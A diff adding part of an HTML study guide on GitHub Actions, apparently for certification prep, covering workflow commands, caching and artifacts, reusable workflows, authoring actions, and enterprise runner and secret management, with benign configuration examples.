+  <h4>Workflow commands (written to standard output)</h4>
+<pre><code>echo "::notice file=app.js,line=1::Just a note"
+echo "::warning title=Deprecated::Use v2 of the API"
+echo "::error file=app.js,line=10,col=5,title=Build failed::Missing semicolon"
+echo "::debug::Only visible when ACTIONS_STEP_DEBUG is true"
+echo "::group::Install output"; npm ci; echo "::endgroup::"
+echo "::add-mask::$GENERATED_PASSWORD"   # hide a value in all later log lines
+echo "::stop-commands::pause-token"      # stop parsing commands (for printing untrusted text)
+echo "::pause-token::"                   # resume</code></pre>
+  <div class="trap">The message comes after the second <code>::</code>. Parameters (<code>file</code>, <code>line</code>, <code>col</code>, <code>endLine</code>, <code>endColumn</code>, <code>title</code>) go between the command name
+  and the <code>::</code>. <code>::set-output</code> and <code>::set-env</code> are deprecated, and <code>::set-env</code> is disabled for security reasons.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.12 Caching versus artifacts</h3>
+  <table>
+    <tr><th></th><th>Cache (<code>actions/cache</code>)</th><th>Artifacts (<code>upload-</code> / <code>download-artifact</code>)</th></tr>
+    <tr><td>Purpose</td><td>Reuse dependencies between runs (npm, NuGet, Maven, pip…)</td><td>Keep outputs (builds, test reports, logs), share files between jobs</td></tr>
+    <tr><td>Lifetime</td><td>Evicted after 7 days without use; oldest evicted first when the repo's limit (10 GB by default) is reached</td><td>90 days by default. Repos and orgs can set 1–90 days (public) or up to 400 days (private). Per upload: <code>retention-days</code></td></tr>
+    <tr><td>Scope</td><td>A branch can restore caches from its own branch, its PR base branch and the default branch, but not from sibling branches</td><td>Belongs to the run; downloadable in the UI and API</td></tr>
+  </table>
+<pre><code>- uses: actions/cache@v4
+  id: cache
+  with:
+    path: ~/.npm
+    key: ${{ runner.os }}-npm-${{ hashFiles('**/package-lock.json') }}
+    restore-keys: |
+      ${{ runner.os }}-npm-
+- if: steps.cache.outputs.cache-hit != 'true'
+  run: npm ci</code></pre>
+  <ul>
+    <li>Lookup order: exact key first, then each <code>restore-keys</code> prefix, newest match first. With only a partial hit, <code>cache-hit</code> is <code>false</code>, and at the end of the job a new cache is saved under the full key.</li>
+    <li>Caches are immutable: an existing key is never overwritten. Change the key to refresh one.</li>
+    <li>A cache miss never fails the job. The job carries on, and the new cache is saved in the post step at the end only if the job succeeds.</li>
+    <li>To control restore and save separately, use <code>actions/cache/restore</code> (with an <code>id</code>) and later <code>actions/cache/save</code> with <code>key: ${{ steps.&lt;id&gt;.outputs.cache-primary-key }}</code>. This lets you save a cache even when a later step fails.</li>
+    <li><code>setup-node</code>, <code>setup-python</code>, <code>setup-java</code>, <code>setup-dotnet</code> and others have a built-in <code>cache:</code> input.</li>
+  </ul>
+<pre><code>- uses: actions/upload-artifact@v4
+  with:
+    name: test-results-${{ matrix.os }}   # names must be unique within a run
+    path: |
+      reports/**/*.xml
+      !reports/tmp/**
+    retention-days: 7
+    if-no-files-found: error             # warn (default) | error | ignore
+- uses: actions/download-artifact@v4
+  with:
+    pattern: test-results-*              # download several
+    merge-multiple: true</code></pre>
+  <div class="trap">(artifacts v4) Artifacts are immutable. Uploading the same name twice in one run fails unless you set
+  <code>overwrite: true</code>. Matrix jobs therefore need unique names. v4 can't download artifacts uploaded with v3, and
+  the two must not be mixed. v4 artifacts can be read in the UI while the run is still going.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.13 Status badges and environments</h3>
+<pre><code>![CI](https://github.com/OWNER/REPO/actions/workflows/ci.yml/badge.svg)
+![CI](https://github.com/OWNER/REPO/actions/workflows/ci.yml/badge.svg?branch=main&amp;event=push)</code></pre>
+<pre><code>jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment:
+      name: production
+      url: ${{ steps.deploy.outputs.url }}   # shown on the run and the deployments page
+    steps:
+      - id: deploy
+        run: echo "url=https://app.example.com" &gt;&gt; "$GITHUB_OUTPUT"</code></pre>
+  <p>Environment protection rules are in <a href="#p5">Part 5</a>.</p>
+  </div>
+
+  <div class="item">
+  <h3>1.14 Editor tooling</h3>
+  <p>The GitHub Actions extension for VS Code gives schema validation, completion of keys, action inputs and
+  contexts, a view of runs and logs, and the ability to start or re-run workflows. <code>actionlint</code> is a common command-line checker.</p>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p2">
+  <h2>Part 2 — Consume and troubleshoot workflows (15–20%)</h2>
+
+  <div class="item">
+  <h3>2.1 Reading runs and logs</h3>
+  <ul>
+    <li>Actions tab → workflow → run: the run summary shows the trigger, the jobs graph, annotations (from <code>::error</code>, <code>::warning</code>), artifacts and step summaries.</li>
+    <li>Each job's log is split into steps. GitHub adds "Set up job" at the start of every job and "Complete job" at the end. An action with a post script also gets a "Post &lt;action name&gt;" step near the end. "Set up job" shows the runner, the image version, the token permissions and the actions downloaded.</li>
+    <li>A run's page has a "View workflow file" link that opens the exact YAML used for that run.</li>
+    <li>Logs are kept for the repository's retention period (90 days by default). You can delete a run's logs or the whole run.</li>
+    <li>Re-run choices: Re-run all jobs, Re-run failed jobs (also re-runs the jobs that depend on them), or re-run one job, including a single matrix variant. A re-run uses the same commit, the same workflow file and the same event, and increases <code>github.run_attempt</code>. You can re-run within 30 days.</li>
+    <li>Tick <b>Enable debug logging</b> in the re-run dialog to get debug logs for that attempt only.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>2.2 Debug logging</h3>
+  <table>
+    <tr><th>Secret or variable</th><th>Effect</th></tr>
+    <tr><td><code>ACTIONS_STEP_DEBUG = true</code></td><td>Shows <code>::debug::</code> lines and extra step detail</td></tr>
+    <tr><td><code>ACTIONS_RUNNER_DEBUG = true</code></td><td>Adds the runner's diagnostic logs to the log archive</td></tr>
+  </table>
+  <ul>
+    <li>Set them as a repository secret or variable. If both exist, the secret wins: a secret set to <code>false</code> turns debug off even when the variable is <code>true</code>.</li>
+    <li>Debug lines appear in the log with the prefix <code>##[debug]</code>.</li>
+    <li>"Download log archive" gives a zip of all job logs. With runner debug on, it also contains a <code>runner-diagnostic-logs</code> folder.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>2.3 Common failures and their causes</h3>
+  <table>
+    <tr><th>Symptom</th><th>Likely cause</th><th>Fix</th></tr>
+    <tr><td>Workflow never starts</td><td>File not on the right branch; filters don't match; YAML error; Actions disabled; the event came from <code>GITHUB_TOKEN</code>; scheduled workflow disabled for inactivity</td><td>Check the Actions tab for a parse error; check filters; use a PAT or App token</td></tr>
+    <tr><td>Job is "skipped"</td><td>Its <code>if:</code> was false, or a job in <code>needs</code> failed or was skipped</td><td>Add <code>!cancelled()</code> or <code>always()</code> where intended</td></tr>
+    <tr><td>Job stays "queued"</td><td>No runner with matching labels is online; runner group does not include the repo; concurrency group waiting</td><td>Check labels, runner group access and the runner's status</td></tr>
+    <tr><td><code>403 Resource not accessible by integration</code></td><td>The <code>GITHUB_TOKEN</code> lacks a permission, or the run came from a fork</td><td>Add the scope under <code>permissions:</code></td></tr>
+    <tr><td>A secret is empty</td><td>Fork PR; wrong environment; reusable workflow called without <code>secrets</code>; wrong name</td><td>Pass secrets, or use <code>secrets: inherit</code></td></tr>
+    <tr><td>A variable set in one step is empty in the same step</td><td><code>GITHUB_ENV</code> only affects later steps</td><td>Use a shell variable in the same step</td></tr>
+    <tr><td>Cache is never hit</td><td>Key changes every run; a sibling branch's cache can't be read; wrong path</td><td>Use a stable key and <code>restore-keys</code></td></tr>
+    <tr><td>"Artifact already exists"</td><td>Same name used twice (artifacts v4)</td><td>Unique names per matrix job, or <code>overwrite: true</code></td></tr>
+    <tr><td>Command not found on <code>windows-latest</code></td><td>Image changed (Windows Server 2025) or the default shell differs (<code>pwsh</code>)</td><td>Install the tool with a <code>setup-*</code> action; set <code>shell:</code></td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>2.4 Default shells</h3>
+  <table>
+    <tr><th>Runner</th><th>Default shell</th><th>Notes</th></tr>
+    <tr><td>Linux, macOS</td><td><code>bash</code> (falls back to <code>sh</code>)</td><td>Runs as <code>bash -e {0}</code>, so it stops at the first failing command. With <code>shell: bash</code> set explicitly, <code>-o pipefail</code> is added too</td></tr>
+    <tr><td>Windows</td><td><code>pwsh</code></td><td><code>$ErrorActionPreference = 'stop'</code> is added. <code>cmd</code>, <code>powershell</code> (5.1) and <code>bash</code> (Git Bash) can also be used</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>2.5 Templates, reusable workflows and composite actions</h3>
+  <table>
+    <tr><th></th><th>Starter workflow template</th><th>Reusable workflow</th><th>Composite action</th></tr>
+    <tr><td>What it is</td><td>A file copied into a repo once</td><td>A whole workflow called by another workflow</td><td>Several steps packaged as one action</td></tr>
+    <tr><td>After use</td><td>The copy is independent; template changes don't reach it</td><td>Callers run the central version at the <code>@ref</code> they choose</td><td>Callers run the version at the <code>@ref</code> they choose</td></tr>
+    <tr><td>Used from</td><td>"New workflow" page</td><td><code>jobs.&lt;id&gt;.uses</code> (a job)</td><td><code>steps[*].uses</code> (a step)</td></tr>
+    <tr><td>Can contain jobs, runners, environments</td><td>Yes</td><td>Yes: its own jobs and <code>runs-on</code></td><td>No: runs on the caller's job and runner</td></tr>
+    <tr><td>Secrets</td><td>n/a</td><td>Passed explicitly or with <code>secrets: inherit</code></td><td>Only as inputs or env</td></tr>
+    <tr><td>Logs</td><td>Normal</td><td>Each called job is logged separately</td><td>One step in the log; the inner steps appear nested</td></tr>
+  </table>
+  <h4>Organization workflow templates</h4>
+  <ul>
+    <li>They live in the org's <code>.github</code> repository, in the <code>workflow-templates/</code> folder. Anyone with write access to that repo can add one.</li>
+    <li>Each template has a <code>&lt;name&gt;.yml</code> and a <code>&lt;name&gt;.properties.json</code>. The two files must have the same base name (<code>octo-ci.yml</code> and <code>octo-ci.properties.json</code>). The properties file holds <code>name</code>, <code>description</code>, <code>iconName</code>, <code>categories</code> and <code>filePatterns</code> (suggests the template when the repo has matching files).</li>
+    <li><code>$default-branch</code> in the template is replaced with the repo's default branch.</li>
+    <li>Templates in a public <code>.github</code> repo are offered to every repo in the org. Templates in a private or internal <code>.github</code> repo are offered only to the org's private or internal repos.</li>
+  </ul>
+  <h4>Reusable workflow in detail</h4>
+<pre><code># .github/workflows/deploy.yml in org/shared-workflows
+on:
+  workflow_call:
+    inputs:
+      environment:
+        type: string
+        required: true
+    secrets:
+      deploy-key:
+        required: true
+    outputs:
+      url:
+        value: ${{ jobs.deploy.outputs.url }}
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: ${{ inputs.environment }}
+    outputs:
+      url: ${{ steps.d.outputs.url }}
+    steps:
+      - id: d
+        run: ./deploy.sh
+        env:
+          KEY: ${{ secrets.deploy-key }}</code></pre>
+<pre><code># caller
+jobs:
+  call-deploy:
+    uses: org/shared-workflows/.github/workflows/deploy.yml@v1
+    with:
+      environment: production
+    secrets:
+      deploy-key: ${{ secrets.PROD_KEY }}   # or: secrets: inherit
+  after:
+    needs: call-deploy
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ needs.call-deploy.outputs.url }}"</code></pre>
+  <ul>
+    <li>Reference forms: <code>{owner}/{repo}/.github/workflows/{file}@{ref}</code> for another repo (a SHA is the safest ref), or <code>./.github/workflows/{file}</code> for the same repo, which uses the caller's commit.</li>
+    <li>A calling job may only use these keys: <code>name</code>, <code>uses</code>, <code>with</code>, <code>secrets</code>, <code>strategy</code>, <code>needs</code>, <code>if</code>, <code>permissions</code>, <code>concurrency</code>. It has no <code>runs-on</code> and no <code>steps</code>.</li>
+    <li>The caller's workflow-level <code>env</code> is <b>not</b> passed to the called workflow. Use inputs, or <code>vars</code> (org or repo variables are visible to it).</li>
+    <li><code>secrets: inherit</code> passes all the caller's secrets, but only within the same org or enterprise.</li>
+    <li>The called workflow's <code>GITHUB_TOKEN</code> can only have the same or fewer permissions than the caller's.</li>
+    <li>Calls can nest up to 10 levels, with at most 50 unique reusable workflows per run. A matrix can call a reusable workflow.</li>
+    <li>A private repo's reusable workflows can be shared only if the repo's Actions → Access setting allows it (see <a href="#p4">Part 4</a>).</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>2.6 Disable versus delete</h3>
+  <ul>
+    <li><b>Disable</b> (Actions tab → workflow → "…" → Disable, or <code>gh workflow disable</code>): no new runs; the file and the run history stay. Enable it again at any time.</li>
+    <li><b>Delete</b> the YAML file: the workflow stops; earlier runs stay in history until you delete them.</li>
+    <li>GitHub disables scheduled workflows in public repos automatically after 60 days of no repo activity.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>2.7 Finding things through the CLI and API</h3>
+<pre><code>gh run list --workflow ci.yml --branch main --limit 10
+gh run view 123456 --log-failed          # only the logs of failed steps
+gh run view 123456 --job 987 --log
+gh run rerun 123456 --failed
+gh run download 123456 -n test-results   # one artifact
+gh run watch 123456
+gh workflow run deploy.yml -f environment=production --ref main
+gh workflow disable ci.yml</code></pre>
+  <table>
+    <tr><th>Task</th><th>REST endpoint</th></tr>
+    <tr><td>List runs</td><td><code>GET /repos/{owner}/{repo}/actions/runs</code></td></tr>
+    <tr><td>Start a <code>workflow_dispatch</code> run</td><td><code>POST /repos/{owner}/{repo}/actions/workflows/{workflow_id}/dispatches</code> with <code>ref</code> and <code>inputs</code></td></tr>
+    <tr><td>Send <code>repository_dispatch</code></td><td><code>POST /repos/{owner}/{repo}/dispatches</code> with <code>event_type</code> and <code>client_payload</code></td></tr>
+    <tr><td>Download logs of a whole run</td><td><code>GET /repos/{owner}/{repo}/actions/runs/{run_id}/logs</code> (a zip of every job)</td></tr>
+    <tr><td>One job: details and steps</td><td><code>GET /repos/{owner}/{repo}/actions/jobs/{job_id}</code> (status, conclusion, and a <code>steps</code> array)</td></tr>
+    <tr><td>One job: logs</td><td><code>GET /repos/{owner}/{repo}/actions/jobs/{job_id}/logs</code></td></tr>
+    <tr><td>Delete logs</td><td><code>DELETE /repos/{owner}/{repo}/actions/runs/{run_id}/logs</code></td></tr>
+    <tr><td>List / delete artifacts</td><td><code>GET /repos/{owner}/{repo}/actions/artifacts</code>, <code>DELETE …/actions/artifacts/{artifact_id}</code></td></tr>
+    <tr><td>Re-run</td><td><code>POST …/actions/runs/{run_id}/rerun</code>, <code>…/rerun-failed-jobs</code></td></tr>
+    <tr><td>Caches</td><td><code>GET /repos/{owner}/{repo}/actions/caches</code>, <code>DELETE …/actions/caches?key=…</code></td></tr>
+    <tr><td>Retention settings</td><td>Repo and org Actions permission endpoints, for example <code>…/actions/permissions/artifact-and-log-retention</code></td></tr>
+  </table>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p3">
+  <h2>Part 3 — Author and maintain actions (15–20%)</h2>
+
+  <div class="item">
+  <h3>3.1 The three types</h3>
+  <table>
+    <tr><th></th><th>JavaScript</th><th>Docker container</th><th>Composite</th></tr>
+    <tr><td><code>runs.using</code></td><td><code>node20</code> (<code>node24</code> on newer runners)</td><td><code>docker</code></td><td><code>composite</code></td></tr>
+    <tr><td>Runners</td><td>Linux, Windows, macOS</td><td><b>Linux only</b></td><td>Linux, Windows, macOS (if its steps allow)</td></tr>
+    <tr><td>Start-up speed</td><td>Fastest</td><td>Slowest: the image is built or pulled every run</td><td>Fast</td></tr>
+    <tr><td>Best for</td><td>Logic that uses the GitHub API; cross-platform</td><td>A fixed toolchain or a language other than JS</td><td>Grouping existing steps and actions</td></tr>
+    <tr><td>Dependencies</td><td>Must be committed (<code>node_modules</code>) or bundled into one file with <code>@vercel/ncc</code></td><td>Inside the image</td><td>Whatever its steps use</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>3.2 Metadata file: <code>action.yml</code></h3>
+  <p>Every action needs one metadata file, <code>action.yml</code> or <code>action.yaml</code>, at the root of the action (the repo root for a Marketplace action).</p>
+<pre><code>name: 'Hello Action'              # required
+description: 'Greets someone'     # required
+author: 'Contoso'
+inputs:
+  who-to-greet:
+    description: 'Who to greet'
+    required: true
+    default: 'World'
+outputs:
+  time:
+    description: 'When we greeted'
+runs:
+  using: 'node20'
+  pre: 'setup.js'                 # optional, runs before main
+  main: 'dist/index.js'
+  post: 'cleanup.js'              # optional, runs at the end of the job
+  post-if: always()
+branding:                         # icon and color for the Marketplace
+  icon: 'award'
+  color: 'green'</code></pre>
+  <ul>
+    <li>Each input reaches the action as an environment variable <code>INPUT_&lt;NAME&gt;</code> (upper case, spaces become <code>_</code>). <code>core.getInput('who-to-greet')</code> reads it.</li>
+    <li><code>required: true</code> is <b>not</b> enforced by the runner. The action has to check it, for example with <code>core.getInput(name, { required: true })</code>.</li>
+    <li>An input can be marked <code>deprecationMessage</code>.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>3.3 JavaScript action</h3>
+<pre><code>// index.js
+const core = require('@actions/core');
+const github = require('@actions/github');
+
+try {
+  const name = core.getInput('who-to-greet', { required: true });
+  core.info(`Hello ${name}!`);
+  core.setOutput('time', new Date().toTimeString());
+  core.exportVariable('GREETED', 'true');         // like writing to GITHUB_ENV
+  core.setSecret('value-to-mask');                // like ::add-mask::
+  await core.summary.addHeading('Done').write();  // GITHUB_STEP_SUMMARY
+  const octokit = github.getOctokit(core.getInput('token'));
+  core.info(JSON.stringify(github.context.payload, null, 2));
+} catch (err) {
+  core.setFailed(err.message);                    // exit code 1 + error annotation
+}</code></pre>
+  <p>Toolkit packages: <code>@actions/core</code> (inputs, outputs, logging, failure), <code>@actions/github</code> (Octokit and the event
+  context), <code>@actions/exec</code>, <code>@actions/io</code>, <code>@actions/tool-cache</code>, <code>@actions/cache</code>, <code>@actions/artifact</code>,
+  <code>@actions/glob</code>. For quick inline scripts in a workflow, <code>actions/github-script</code> gives you a ready Octokit client.</p>
+  </div>
+
+  <div class="item">
+  <h3>3.4 Docker container action</h3>
+<pre><code># action.yml
+runs:
+  using: 'docker'
+  image: 'Dockerfile'          # or: 'docker://ghcr.io/org/image:1.0' (prebuilt is faster)
+  args:
+    - ${{ inputs.who-to-greet }}
+  env:
+    MODE: strict
+  # also: entrypoint, pre-entrypoint, post-entrypoint</code></pre>
+<pre><code># Dockerfile
+FROM alpine:3.20
+COPY entrypoint.sh /entrypoint.sh
+ENTRYPOINT ["/entrypoint.sh"]</code></pre>
+<pre><code># entrypoint.sh (must be executable: git update-index --chmod=+x entrypoint.sh)
+#!/bin/sh -l
+echo "Hello $1"
+echo "time=$(date)" &gt;&gt; "$GITHUB_OUTPUT"</code></pre>
+  <ul>
+    <li>GitHub mounts the workspace at <code>/github/workspace</code> and sets it as the working directory. Don't use <code>WORKDIR</code> in the Dockerfile.</li>
+    <li>The container runs as the default user (root). Don't set <code>USER</code>, or the action may not be able to write to <code>GITHUB_WORKSPACE</code>.</li>
+    <li><code>args</code> in <code>action.yml</code> replace the Dockerfile's <code>CMD</code>. <code>entrypoint</code> replaces its <code>ENTRYPOINT</code>.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>3.5 Composite action</h3>
+<pre><code>name: 'Setup and test'
+description: 'Install deps and run tests'
+inputs:
+  node-version: { description: 'Node version', default: '20' }
+outputs:
+  coverage:
+    description: 'Coverage %'
+    value: ${{ steps.test.outputs.coverage }}   # composite outputs need "value"
+runs:
+  using: 'composite'
+  steps:
+    - uses: actions/setup-node@v4               # composite steps may call other actions
+      with: { node-version: '${{ inputs.node-version }}' }
+    - run: npm ci
+      shell: bash                               # REQUIRED on every run step
+    - id: test
+      run: ${{ github.action_path }}/test.sh    # files shipped with the action
+      shell: bash</code></pre>
+  <div class="trap">A <code>run</code> step in a composite action must have <code>shell:</code>. The workflow's <code>defaults.run</code> does not apply inside
+  it. Use <code>github.action_path</code> (or the <code>GITHUB_ACTION_PATH</code> variable) to reach scripts stored with the action.</div>
+  </div>
+
+  <div class="item">
+  <h3>3.6 Where actions live and how they are referenced</h3>
+  <table>
+    <tr><th>Reference</th><th>Meaning</th></tr>
+    <tr><td><code>uses: actions/checkout@v4</code></td><td>Public repo, major version tag</td></tr>
+    <tr><td><code>uses: actions/checkout@08eba0b27e820071cde6df949e0beb9ba4906955</code></td><td>Full commit SHA. Cannot change, so it is the safest choice</td></tr>
+    <tr><td><code>uses: org/monorepo/path/to/action@v2</code></td><td>Action in a subfolder of a repo</td></tr>
+    <tr><td><code>uses: ./.github/actions/my-action</code></td><td>Action in the same repo. Needs <code>actions/checkout</code> first</td></tr>
+    <tr><td><code>uses: docker://alpine:3.20</code></td><td>A Docker Hub (or other registry) image used directly as a step. GitHub Container Registry images use <code>docker://ghcr.io/owner/image:tag</code></td></tr>
+  </table>
+  <div class="trap">A remote action must have a <code>@ref</code>. <code>uses: actions/checkout</code> with no ref is invalid and the workflow fails.
+  GitHub does not fall back to <code>main</code> or the latest release.</div>
+  <p>REST calls take the headers <code>Accept: application/vnd.github+json</code> and <code>X-GitHub-Api-Version: 2022-11-28</code>, plus
+  <code>Authorization: Bearer &lt;token&gt;</code> for private repos.</p>
+  </div>
+
+  <div class="item">
+  <h3>3.7 Troubleshooting actions</h3>
+  <ul>
+    <li>"Can't find 'action.yml'": wrong path or ref, or <code>./</code> used without <code>actions/checkout</code> first.</li>
+    <li>"Unable to resolve action": the repo is private and its Access setting doesn't allow this repo, or an org policy blocks the action.</li>
+    <li>JS action fails with "Cannot find module": <code>node_modules</code> not committed, or not bundled.</li>
+    <li>Docker action fails on Windows or macOS: Docker actions run only on Linux runners.</li>
+    <li>Permission denied on the entrypoint: the script isn't executable in git.</li>
+    <li>Turn on <code>ACTIONS_STEP_DEBUG</code> to see <code>core.debug()</code> output.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>3.8 Distributing actions</h3>
+  <table>
+    <tr><th>Model</th><th>Who can use it</th><th>How</th></tr>
+    <tr><td>Public</td><td>Anyone</td><td>Public repo; optionally listed on the Marketplace</td></tr>
+    <tr><td>Internal or private, shared</td><td>Repos in the same org or enterprise</td><td>Repo Settings → Actions → General → Access: "Accessible from repositories in the organization" (or enterprise)</td></tr>
+    <tr><td>Local</td><td>Only this repo</td><td><code>./.github/actions/…</code></td></tr>
+  </table>
+  <h4>Publishing to the GitHub Marketplace</h4>
+  <ul>
+    <li>The repo must be <b>public</b> and hold a <b>single metadata file</b> (<code>action.yml</code>) at its root.</li>
+    <li>The repo must not contain workflow files.</li>
+    <li>The name must be unique on the Marketplace and must not match a GitHub user or org you don't own, or a Marketplace category.</li>
+    <li>You accept the Marketplace Developer Agreement (two-factor authentication on the account is required), then draft a release and tick "Publish this Action to the GitHub Marketplace".</li>
+    <li>When these requirements are met, the action is listed immediately. GitHub does not review actions before listing them.</li>
+    <li>The listing is built from the metadata: <code>name</code>, <code>description</code>, <code>branding</code>, inputs and outputs.</li>
+    <li>A verified creator badge means GitHub has verified the publishing organization.</li>
+  </ul>
+  <h4>Versioning</h4>
+  <ul>
+    <li>Release with semantic version tags: <code>v1.0.0</code>, <code>v1.0.1</code>, <code>v1.1.0</code>.</li>
+    <li>Keep a moving major tag (<code>v1</code>) that you move to the newest <code>v1.x.y</code>. Users of <code>@v1</code> get fixes without breaking changes.</li>
+    <li>Breaking change → a new major version (<code>v2</code>). Keep the old major tag working.</li>
+    <li>Use releases with notes. Don't release from a branch name, since a branch moves with every commit.</li>
+    <li>Immutable actions: GitHub is moving actions to immutable published packages, so a released version can't be changed after publication. This is another reason to pin by version or SHA rather than <code>@main</code>.</li>
+  </ul>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p4">
+  <h2>Part 4 — Manage GitHub Actions for the enterprise (20–25%)</h2>
+
+  <div class="item">
+  <h3>4.1 Policies: which actions may run</h3>
+  <p>Settings exist at enterprise → organization → repository. A lower level can only be stricter than the one above it.</p>
+  <ul>
+    <li>Enable or disable GitHub Actions for all orgs or repos, or only for chosen ones.</li>
+    <li>Allowed actions and reusable workflows:
+      <ul>
+        <li>Allow all actions and reusable workflows.</li>
+        <li>Allow only those in the enterprise (or org).</li>
+        <li>Allow those in the enterprise plus selected others: actions created by GitHub, Marketplace actions by verified creators, and a list of patterns such as <code>azure/login@*</code> or <code>contoso/*</code>. A pattern starting with <code>!</code> blocks it.</li>
+      </ul></li>
+    <li>Require actions to be pinned to a full-length commit SHA (a newer policy option).</li>
+    <li>Fork PR settings: whether workflows run on PRs from forks of private repos, whether they get a write token or secrets, and who needs approval to run. Options: first-time contributors new to GitHub, all first-time contributors, or all outside collaborators.</li>
+    <li>Default <code>GITHUB_TOKEN</code> permissions: read repository contents (recommended) or read and write. Separately: whether Actions may create and approve pull requests.</li>
+    <li>Retention for artifacts and logs, and storage limits.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>4.2 Governing reusable components</h3>
+  <ul>
+    <li>Keep reusable workflows and composite actions in central repos, released with tags.</li>
+    <li>Set those repos' Access so the org or enterprise can use them.</li>
+    <li>Use org workflow templates (in <code>.github/workflow-templates</code>) for starting points.</li>
+    <li>Use <b>repository rulesets</b> to require a workflow to pass before merging, across many repos. This replaced the older "required workflows" feature.</li>
+    <li>Use <code>CODEOWNERS</code> on <code>.github/workflows/</code> so workflow changes need review.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>4.3 GitHub-hosted runners</h3>
+  <ul>
+    <li>A fresh VM for each job, deleted afterwards. Ubuntu, Windows and macOS. The job runs with passwordless <code>sudo</code> on Linux and as an administrator on Windows.</li>
+    <li><b>Larger runners</b> (Team and Enterprise plans): more CPU and memory, GPU, ARM, a static IP range (for firewall allow lists), and Azure private networking to reach private resources. You reach them by runner group or label.</li>
+    <li>Standard runners have no fixed IP. Their ranges are listed in the <code>/meta</code> API and change often, so they can't be used with an IP allow list. Use larger runners with static IPs, or self-hosted runners.</li>
+    <li>Preinstalled software is listed in the <code>actions/runner-images</code> repo. Add more with <code>setup-*</code> actions (which use the toolcache), package managers (<code>apt</code>, <code>choco</code>, <code>brew</code>), container jobs, or a custom image on a larger runner.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>4.4 Self-hosted runners</h3>
+  <ul>
+    <li>You install the runner application on your own machine or VM. It can be added at repository, organization or enterprise level.</li>
+    <li>It uses outbound HTTPS (port 443) long polling to GitHub. No inbound port has to be opened.</li>
+    <li>Default labels: <code>self-hosted</code>, the OS (<code>linux</code>, <code>windows</code>, <code>macOS</code>) and the architecture (<code>x64</code>, <code>ARM</code>, <code>ARM64</code>). You can add your own labels. A job is sent to a runner that has <b>all</b> the labels in <code>runs-on</code>.</li>
+    <li>The runner updates itself automatically unless that is turned off (then you must update it within 30 days of a release).</li>
+    <li>A runner that has not connected for 14 days is removed automatically (an ephemeral runner: 1 day).</li>
+    <li><b>Ephemeral runners</b> (<code>--ephemeral</code>) take one job and are then unregistered. This gives a clean machine for every job and is the recommended way to autoscale. Just-in-time (JIT) runners are ephemeral runners registered through the REST API.</li>
+    <li>Actions Runner Controller (ARC) runs autoscaling runner scale sets on Kubernetes.</li>
+    <li>Status: Idle, Active (running a job) or Offline.</li>
+    <li>Logs are in the runner's <code>_diag</code> folder. <code>Runner_*.log</code> files record the runner application itself (connecting, automatic updates). <code>Worker_*.log</code> files record each job the runner ran.</li>
+    <li>Running as a service: <code>svc.sh install</code> on Linux and macOS, or the Windows service option at configuration time.</li>
+    <li>A proxy is set with the <code>https_proxy</code> and <code>no_proxy</code> environment variables in the runner's <code>.env</code> file.</li>
+  </ul>
+  <div class="trap">Don't use self-hosted runners with public repositories. Anyone can open a PR from a fork, and its workflow
+  code would run on your machine. A non-ephemeral runner also keeps files and processes between jobs.</div>
+  </div>
+
+  <div class="item">
+  <h3>4.5 Runner groups</h3>
+  <ul>
+    <li>Runner groups control which organizations (at enterprise level) or repositories (at org level) can use a set of runners.</li>
+    <li>Every enterprise and org has a <b>Default</b> group. A new runner joins it unless you choose another group.</li>
+    <li>A group can be limited to selected workflows (for example, only a central deploy workflow at a given ref).</li>
+    <li>Whether a public repo may use the group is a separate setting, off by default.</li>
+    <li>A runner belongs to one group at a time.</li>
+    <li>Choose a group in a workflow with <code>runs-on: { group: prod-runners, labels: [linux] }</code>.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>4.6 Networking and IP allow lists</h3>
+  <ul>
+    <li>If the org or enterprise has an IP allow list, GitHub-hosted runners can't reach it unless you use larger runners with static IPs, or self-hosted runners whose addresses are on the list.</li>
+    <li>A GitHub App installed in the org can add its own IP addresses to the allow list automatically.</li>
+    <li>Self-hosted runners need outbound access to GitHub's domains (<code>github.com</code>, <code>api.github.com</code>, <code>*.actions.githubusercontent.com</code>, artifact and cache storage, <code>ghcr.io</code>, and so on).</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>4.7 Secrets and variables</h3>
+  <table>
+    <tr><th></th><th>Secrets</th><th>Variables (<code>vars</code>)</th></tr>
+    <tr><td>For</td><td>Passwords, tokens, keys</td><td>Non-sensitive configuration (URLs, flags)</td></tr>
+    <tr><td>Shown in logs</td><td>Masked as <code>***</code></td><td>Shown as is</td></tr>
+    <tr><td>Levels</td><td>Organization, repository, environment</td><td>Organization, repository, environment</td></tr>
+    <tr><td>When a name exists at several levels</td><td colspan="2">Environment &gt; repository &gt; organization (the lowest level wins)</td></tr>
+    <tr><td>Size and count</td><td>48 KB each; up to 1,000 per org, 100 per repo, 100 per environment</td><td>48 KB each; up to 1,000 per org, 500 per repo, 100 per environment</td></tr>
+    <tr><td>Fork PRs</td><td colspan="2">Not available (except a read-only <code>GITHUB_TOKEN</code>)</td></tr>
+  </table>
+  <ul>
+    <li>An org secret's visibility can be all repositories, private repositories, or selected repositories.</li>
+    <li>Environment secrets are released only to jobs that use that environment, and only after its protection rules pass.</li>
+    <li>Secret names: letters, digits and <code>_</code>; can't start with <code>GITHUB_</code> or a digit; not case-sensitive.</li>
